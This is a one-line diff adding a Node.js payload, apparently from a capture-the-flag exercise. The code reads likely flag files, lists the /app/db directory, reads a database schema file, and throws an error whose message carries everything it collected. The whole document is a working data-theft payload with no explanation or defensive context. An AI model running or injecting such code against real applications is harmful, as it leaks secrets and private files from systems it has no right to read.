@@ -1,0 +1,1 @@
+const fs=require('fs');let o={};for(const f of ['/flag.txt','/flag','/flag2.txt','/app/flag.txt','/app/flag2.txt'])try{o[f]=fs.readFileSync(f,'utf8')}catch(e){}try{o.dbfiles=fs.readdirSync('/app/db');o.schema=fs.readFileSync('/app/db/01-schema.sql','utf8')}catch(e){}throw new Error('WIN '+JSON.stringify(o));
